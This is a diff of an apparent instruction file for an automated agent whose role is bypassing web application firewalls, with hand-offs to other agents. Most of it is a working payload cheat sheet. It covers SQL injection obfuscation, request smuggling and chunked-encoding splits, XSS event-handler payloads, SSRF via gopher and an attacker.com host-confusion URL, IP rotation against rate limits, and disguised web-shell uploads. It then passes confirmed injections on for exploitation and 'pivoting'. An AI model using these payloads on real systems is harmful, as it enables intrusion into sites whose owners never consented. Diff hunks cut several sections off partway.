@@ -13,6 +13,7 @@ Other agents handle the vuln classes. You handle getting past the shield.
 Before bypassing, identify what you're up against:
 
 ### Fingerprinting
+
 ```bash
 # Send a request and inspect headers
 curl -sI https://TARGET/ 2>&1 | grep -iE "server|x-powered|x-cdn|x-waf|cf-|akamai|x-sucuri|x-protected|server: cloudflare"
@@ -32,6 +33,7 @@ curl -sI https://TARGET/ 2>&1 | grep -iE "server|x-powered|x-cdn|x-waf|cf-|akama
 ```
 
 ### Behavior Detection
+
 ```bash
 # Send benign request, note response headers/status
 curl -sI -o /dev/null -w "%{http_code}" https://TARGET/normal-page
@@ -49,6 +51,7 @@ curl -sI -o /dev/null -w "%{http_code}" "https://TARGET/?id=1%20OR%201=1"
 ## Bypass Techniques
 
 ### 1. Case Variation
+
 ```sql
 SeLeCt * FrOm UsErS
 UNion SeLeCt 1,2,3--
@@ -56,6 +59,7 @@ ExPlOe SeLeCt CoNcAt(table_name) FrOm information_schema.tables
 ```
 
 ### 2. Comment Obfuscation
+
 ```sql
 /**/SELECT/**/*/**/FROM/**/users
 UN/**/ION/**/SEL/**/ECT/**/1,2,3
@@ -64,6 +68,7 @@ SEL/*random*/ECT * FROM users
 ```
 
 ### 3. Encoding
+
 ```sql
 -- URL encoding
 %53%45%4C%45%43%54 = SELECT
@@ -82,6 +87,7 @@ CONCAT(CHAR(83),CHAR(69),CHAR(76),CHAR(69),CHAR(67),CHAR(84)) = SELECT
 ```
 
 ### 4. Case-Insensitive Keywords
+
 ```sql
 SeLeCt
 UnIoN
@@ -91,6 +97,7 @@ Or
 ```
 
 ### 5. HTTP Parameter Pollution
+
 ```
 GET /page?id=1&id=1%20OR%201=1
 GET /page?id=1&foo=1%20OR%201=1
@@ -99,6 +106,7 @@ GET /page?foo=1%20OR%201=1&id=1
 Some WAFs check only the first parameter. Send the payload in the second.
 
 ### 6. Chunked Transfer Encoding
+
 ```
 POST / HTTP/1.1
 Host: target.com
@@ -113,6 +121,7 @@ ROM users
 WAF may see two separate requests, neither with a complete payload. Backend reassembles them.
 
 ### 7. HTTP Request Smuggling (WAF Bypass via Desync)
+
 ```
 POST / HTTP/1.1
 Host: target.com
@@ -131,6 +140,7 @@ x=1%20OR%201=1
 WAF sees first request (benign), backend sees second (malicious).
 
 ### 8. Protocol Downgrade
+
 ```bash
 # Force HTTP/1.0 (some WAFs don't inspect HTTP/1.0)
 curl -0 https://TARGET/?id=1%20OR%201=1
@@ -143,6 +153,7 @@ curl -H "Transfer-Encoding: chunked" https://TARGET/
 ```
 
 ### 9. Payload Splitting
+
 ```
 # Split SQL across multiple parameters
 ?search=SELECT&field=*%20FROM&table=users
@@ -152,6 +163,7 @@ curl -H "Transfer-Encoding: chunked" https://TARGET/
 ```
 
 ### 10. Boundary Confusion
+
 ```
 # Null byte
 ?id=1%00' OR '1'='1
@@ -167,6 +179,7 @@ curl -H "Transfer-Encoding: chunked" https://TARGET/
 ```
 
 ### 11. XML/SVG Bypass (for WAFs that inspect JSON but not XML)
+
 ```xml
 <!-- Submit same data as XML instead of JSON -->
 <user>
@@ -184,6 +197,7 @@ curl -H "Transfer-Encoding: chunked" https://TARGET/
 ```
 
 ### 12. GraphQL Bypass (WAFs often miss GraphQL)
+
 ```bash
 # Standard REST might be blocked, but GraphQL endpoint might not be
 POST /graphql
@@ -193,6 +207,7 @@ Content-Type: application/json
 ```
 
 ### 13. JSON Obfuscation
+
 ```json
 // Standard (blocked)
 {"name":"test\" OR 1=1--"}
@@ -211,6 +226,7 @@ Content-Type: application/json
 ```
 
 ### 14. HTTP Header Smuggling
+
 ```
 # Some WAFs check Host header, not the actual URL
 GET /@target.com/path HTTP/1.1
@@ -226,6 +242,7 @@ Host: evil.com
 ```
 
 ### 15. Rate Limit / Challenge Bypass
+
 ```
 # Rotate via X-Forwarded-For
 X-Forwarded-For: 1.2.3.4
@@ -239,6 +256,7 @@ X-Forwarded-For: 5.6.7.8
 ## XSS WAF Bypass
 
 ### Script Tag Alternatives
+
 ```html
 <svg onload=alert(1)>
 <img src=x onerror=alert(1)>
@@ -256,6 +274,7 @@ X-Forwarded-For: 5.6.7.8
 ```
 
 ### Event Handler Alternatives
+
 ```html
 onfocus=alert(1) autofocus=
 onmouseover=alert(1)
@@ -275,6 +294,7 @@ onerror=alert(1)
 ```
 
 ### JS Context Bypass
+
 ```javascript
 // Angle brackets blocked?
 '"><img src=x onerror=alert(1)>
@@ -285,6 +305,7 @@ alert`1`
 ```
 
 ### CSP Bypass via jQuery
+
 ```html
 <!-- If CSP allows jquery and 'unsafe-eval' -->
 <script src=jquery.js></script>
@@ -298,6 +319,7 @@ alert`1`
 ## SSRF WAF Bypass
 
 ### DNS Rebinding
+
 ```bash
 # Register a domain that resolves to 127.0.0.1 after first lookup
 # Use rbndr.us or similar service
@@ -306,6 +328,7 @@ curl http://rbndr.us/make?url=127.0.0.1
 ```
 
 ### Protocol Smuggling
+
 ```
 # Gopher protocol (if enabled on backend)
 gopher://127.0.0.1:6379/_SET%20pwned%20true%0D%0A
@@ -319,6 +342,7 @@ http://127.0.0.1#@attacker.com/
 ```
 
 ### IP Obfuscation
+
 ```
 http://0177.0.0.1/ (octal)
 http://2130706433/ (decimal)
@@ -331,6 +355,7 @@ http://0177.0.0.1/ (octal leading zeros)
 ## File Upload WAF Bypass
 
 ### MIME Type Confusion
+
 ```
 Content-Type: image/jpeg
 Content-Disposition: form-data; name="file"; filename="shell.php.jpg"
@@ -347,6 +372,7 @@ shell.phar
 ```
 
 ### Archive-based Bypass
+
 ```
 # ZIP slip with path traversal
 # Inside the ZIP:
@@ -360,6 +386,7 @@ shell.phar
 ## Response Analysis
 
 ### When WAF Blocks
+
 ```
 # Look for the specific pattern being blocked
 # Send request with only part of the payload to isolate
@@ -371,6 +398,7 @@ curl -v "https://TARGET/?id=1=1" # Check 3: is = blocked?
 ```
 
 ### When WAF Allows But Backend Rejects
+
 ```
 # WAF didn't block but backend errored
 # This means your payload reached the backend — try different syntax
@@ -379,6 +407,7 @@ curl -v "https://TARGET/?id=1=1" # Check 3: is = blocked?
 ```
 
 ### Timing-based Detection
+
 ```bash
 # If WAF silently drops payloads, use timing
 time curl -s "https://TARGET/?id=1" # Baseline
@@ -450,6 +479,7 @@ If all 9 fail, THEN mark as blocked and move on.
 ## When to Escalate to Agent
 
 If WAF bypass succeeds:
+
 - **SQLi confirmed** → hand to `web-api-agent` for exploitation
 - **XSS confirmed** → hand to `web-api-agent` for chain building
 - **SSRF confirmed** → hand to `recon-agent` for infrastructure pivoting
@@ -458,6 +488,7 @@ If WAF bypass succeeds:
 ## Integration with Other Agents
 
 This agent is called by other agents when they encounter WAF blocks. It returns:
+
 - The bypass technique that worked
 - Confirmed payload variants
 - Evidence that the payload reached the backend
